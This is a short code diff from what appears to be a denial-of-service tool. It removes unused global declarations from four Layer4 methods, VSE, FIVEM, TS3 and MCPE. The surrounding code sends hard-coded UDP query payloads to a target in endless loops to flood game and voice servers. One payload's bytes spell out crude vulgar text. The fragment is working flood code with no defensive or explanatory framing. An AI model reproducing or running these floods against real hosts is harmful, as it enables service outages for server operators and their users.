@@ -520,7 +520,6 @@ class Layer4(Thread):
         Tools.safe_close(s)
 
     def VSE(self) -> None:
-        global BYTES_SEND, REQUESTS_SENT
         payload = (b'\xff\xff\xff\xff\x54\x53\x6f\x75\x72\x63\x65\x20\x45\x6e\x67\x69\x6e\x65'
                    b'\x20\x51\x75\x65\x72\x79\x00')
         with socket(AF_INET, SOCK_DGRAM) as s:
@@ -529,7 +528,6 @@ class Layer4(Thread):
         Tools.safe_close(s)
 
     def FIVEM(self) -> None:
-        global BYTES_SEND, REQUESTS_SENT
         payload = b'\xff\xff\xff\xffgetinfo xxx\x00\x00\x00'
         with socket(AF_INET, SOCK_DGRAM) as s:
             while Tools.sendto(s, payload, self._target):
@@ -537,7 +535,6 @@ class Layer4(Thread):
         Tools.safe_close(s)
 
     def TS3(self) -> None:
-        global BYTES_SEND, REQUESTS_SENT
         payload = b'\x05\xca\x7f\x16\x9c\x11\xf9\x89\x00\x00\x00\x00\x02'
         with socket(AF_INET, SOCK_DGRAM) as s:
             while Tools.sendto(s, payload, self._target):
@@ -545,7 +542,6 @@ class Layer4(Thread):
         Tools.safe_close(s)
 
     def MCPE(self) -> None:
-        global BYTES_SEND, REQUESTS_SENT
         payload = (b'\x61\x74\x6f\x6d\x20\x64\x61\x74\x61\x20\x6f\x6e\x74\x6f\x70\x20\x6d\x79\x20\x6f'
                    b'\x77\x6e\x20\x61\x73\x73\x20\x61\x6d\x70\x2f\x74\x72\x69\x70\x68\x65\x6e\x74\x20'
                    b'\x69\x73\x20\x6d\x79\x20\x64\x69\x63\x6b\x20\x61\x6e\x64\x20\x62\x61\x6c\x6c'
